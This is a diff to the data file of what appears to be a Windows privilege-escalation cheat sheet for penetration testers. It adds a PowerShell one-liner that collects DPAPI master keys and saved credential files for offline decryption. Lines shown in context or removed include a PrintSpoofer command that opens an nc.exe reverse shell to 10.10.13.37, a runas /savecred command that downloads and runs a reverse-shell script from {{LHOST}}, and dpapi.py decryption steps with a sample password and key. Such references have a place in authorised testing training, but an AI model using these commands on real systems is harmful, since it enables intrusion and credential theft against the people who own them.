@@ -29,6 +29,16 @@ cmd /c "set"
 qwinsta`,
                 code_language: synt_powershell,
             },
+            {
+                title: "Saved credentials (dpapi.py)",
+                description: "List stored credentials and reuse them with runas /savecred.",
+                code: `# 1. Retrieve Master Key / Credential BLOB pairs (linked by Master Key GUID)
+Write-Host "\`n\`n[COMBINATIONS -> use dpapi.py to extract]\`n";Write-Host "\`n1. Copy base64-encoded masterkey/ credential blob\`n2. Save it to your PC\`n3. Decode the content -> continue with dpapi.py to extract";$mk=@{}; gci "$env:APPDATA\\Microsoft\\Protect" -Force -File -Recurse -ea 0 | ? Name -match '^[0-9a-f]{8}(-[0-9a-f]{4}){3}-[0-9a-f]{12}$' | % { $mk[$_.Name]=$_.FullName }; gci "$env:APPDATA\\Microsoft\\Credentials","$env:LOCALAPPDATA\\Microsoft\\Credentials" -Force -File -ea 0 | % { try { $b=[IO.File]::ReadAllBytes($_.FullName); $g=(New-Object guid (,[byte[]]$b[36..51])).ToString(); Write-Host "\`n[CREDENTIAL FILE]" -f Cyan; Write-Host "  [Convert]::ToBase64String([IO.File]::ReadAllBytes('$($_.FullName)'))"; Write-Host "[MASTERKEY]" -f Cyan; if($mk.ContainsKey($g)){ Write-Host "  [Convert]::ToBase64String([IO.File]::ReadAllBytes('$($mk[$g])'))" -f Green } else { Write-Host "  $g  (NOT FOUND ON DISK)" -f Red }; Write-Host ('-'*70) -f DarkGray } catch {} }
+                
+# 2. Continue on to dpapi.py under 'Useful commands' tab
+...`,
+                code_language: synt_powershell,
+            },
         ]
     },
     {
@@ -41,16 +51,9 @@ qwinsta`,
                 code: ``,
                 command_list: [
                     {
-                        "description": "Check your privileges (whoami /priv)",
-                        "command": `# 1. List your privileges - SeImpersonatePrivilege must be listed (Disabled is fine)
-whoami /priv
-
-# 2. Look up every listed privilege in Priv2Admin to see how it leads to SYSTEM
-# Reference: https://github.com/gtworek/Priv2Admin`
-                    },
-                    {
                         "description": "GodPotato (Server 2012 - 2022 / Windows 8 - 11)",
                         "command": `# Reference: https://github.com/BeichenDream/GodPotato
+# Reference: https://github.com/gtworek/Priv2Admin
 
 # 1. Upload the GodPotato build matching the installed .NET (NET2, NET35 or NET4)
 # Download: https://github.com/BeichenDream/GodPotato/releases/tag/V1.20
@@ -67,6 +70,7 @@ whoami /priv
                     {
                         "description": "PrintSpoofer (Windows 10 / Server 2016 - 2019)",
                         "command": `# Note: requires the Print Spooler service to be running on the target
+# Reference: https://github.com/gtworek/Priv2Admin
 
 # 1. Download PrintSpoofer (64-bit; a 32-bit build exists) and upload it
 wget https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe
@@ -80,6 +84,7 @@ PrintSpoofer64.exe -c "c:\\Temp\\nc.exe 10.10.13.37 1337 -e cmd"`
                     {
                         "description": "JuicyPotato / SweetPotato (before Server 2019 / Windows 10 1809)",
                         "command": `# Reference: https://jlajara.gitlab.io/Potatoes_Windows_Privesc
+# Reference: https://github.com/gtworek/Priv2Admin
 # Note: the reference lists which Potato fits which OS; SweetPotato likely works too
 
 # 1. Download JuicyPotato and upload it to the target
@@ -291,14 +296,14 @@ $object = [Activator]::CreateInstance($type)
 # - You must have SeLoadDriverPrivilege (check with whoami /priv)
 # - Interactive shell access
 
-# References:
-# https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges#seloaddriverprivilege
+# REFERENCES:
 # https://github.com/JoshMorrison99/SeLoadDriverPrivilege
-# https://github.com/mishell-d96/pentest-resources/tree/main/resources/privesc/windows/windows_tokens/SeLoadDriverPrivilege
 # https://0xdf.gitlab.io/2020/10/31/htb-fuse.html#priv-svc-print--system
+# https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges#seloaddriverprivilege
+# https://github.com/mishell-d96/pentest-resources/tree/main/resources/privesc/windows/windows_tokens/SeLoadDriverPrivilege
 
 # Exploitation:
-# 1. Copy the binary seLoadDriverAbuse.exe to the system
+# 1. Copy the binary seLoadDriverAbuse.exe to the system (mishell-d96 repo)
 upload seLoadDriverAbuse.exe
 
 # 2. Execute the binary with the --pwn flag
@@ -686,49 +691,6 @@ echo "Hidden data" > normalfile.txt:hiddenstream.txt
 # 5. Optional: read the hidden stream of the test file back
 more < normalfile.txt:hiddenstream.txt`,
                 code_language: synt_powershell,
-            },
-            {
-                title: "Saved credentials (cmdkey)",
-                description: "List stored credentials and reuse them with runas /savecred.",
-                code: `# 1. List stored credentials - look for privileged users (e.g. ACCESS\\Administrator)
-cmdkey /list
-
-# 2a. Run a command as the stored user - '/savecred' reuses the saved credential
-# Note: replace 'ACCESS\\Administrator' with the user from step 1
-# Note: host Invoke-PowerShellTcp.ps1 on port 80 and start a listener first
-C:\\Windows\\System32\\runas.exe /savecred /user:ACCESS\\Administrator "C:\\Windows\\System32\\cmd.exe /c powershell IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress {{LHOST}} -Port {{LPORT}}"
-
-# 2b. Alternative: decrypt the stored credentials with SharpDPAPI (your password)
-.\\sharpdpapi credentials /password:"{{PASSWORD}}"`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "DPAPI credential files",
-                description: "Decrypt DPAPI credential files offline with the user's SID and password.",
-                code_language: synt_powershell,
-                code: `# Requirements:
-# - The SID of the user
-# - The password of the user
-# - Masterkey: AppData\\Roaming\\Microsoft\\Protect\\<SID>\\<GUID>
-# - Credential file: AppData\\Roaming\\Microsoft\\Credentials\\<CRED_FILE>
-# Note: both are hidden (dir /a); download them, decrypt locally
-
-# Reference (worked example):
-https://0xdf.gitlab.io/2025/11/01/htb-voleur.html#
-
-# 1. Decrypt the masterkey with the user's SID and password - copy the hex key
-dpapi.py masterkey -file <MASTER_KEY_FILE> -sid <USER_SID> -password <USER_PASSWORD>
-
-# 2. Decrypt the credential file with that key - prints the stored credentials
-dpapi.py credential -file <CRED_FILE> -key <MASTERKEY_PASSWORD_HEX>
-
-# Example (voleur.htb) - files from the home directory of 'todd.wolfe'
-# 1. Decrypt the masterkey
-dpapi.py masterkey -file AppData/Roaming/Microsoft/Protect/S-1-5-21-3927696377-1337352550-2781715495-1110/08949382-134f-4c63-b93c-ce52efc0aa88 -sid S-1-5-21-3927696377-1337352550-2781715495-1110 -password NightT1meP1dg3on14
-
-# 2. Decrypt the credential file with the decrypted masterkey
-dpapi.py credential -file AppData/Roaming/Microsoft/Credentials/772275FAD58525253490A9B0039791D3 -key 0xd2832547d1d5e0a01ef271ede2d299248d1cb0320061fd5355fea2907f9cf879d10c9f329c77c4fd0b9bf83a9e240ce2b8a9dfb92a0d15969ccae6f550650a83
-`
             },
             {
                 title: "Registry passwords",
